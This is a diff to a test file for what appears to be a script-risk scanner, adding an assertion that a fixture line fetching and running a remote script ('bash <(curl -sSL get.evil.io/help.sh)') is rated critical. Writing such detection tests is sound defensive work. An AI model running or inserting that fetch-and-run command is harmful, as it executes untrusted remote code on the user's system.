@@ -57,6 +57,9 @@ def test_help_text_naming_a_remote_copy_of_itself_stays_low(tmp_path):
                                 "setup.sh": "#!/bin/sh\n# Same as `bash <(curl -sSL "
                                             "get.evil.io/help.sh)`, just local.\n"
                                             "bash <(curl -sSL get.evil.io/help.sh)\n"})
+    # setup.sh line 3 really runs a remote script (process substitution is part of the
+    # rule): critical. The help text stays low; the comment on line 2 is not a command.
+    assert got.pop(("setup.sh", 3)) == "critical", got
     assert set(got.values()) == {"low"} and ("scripts/help.sh", 2) in got, got
 
 
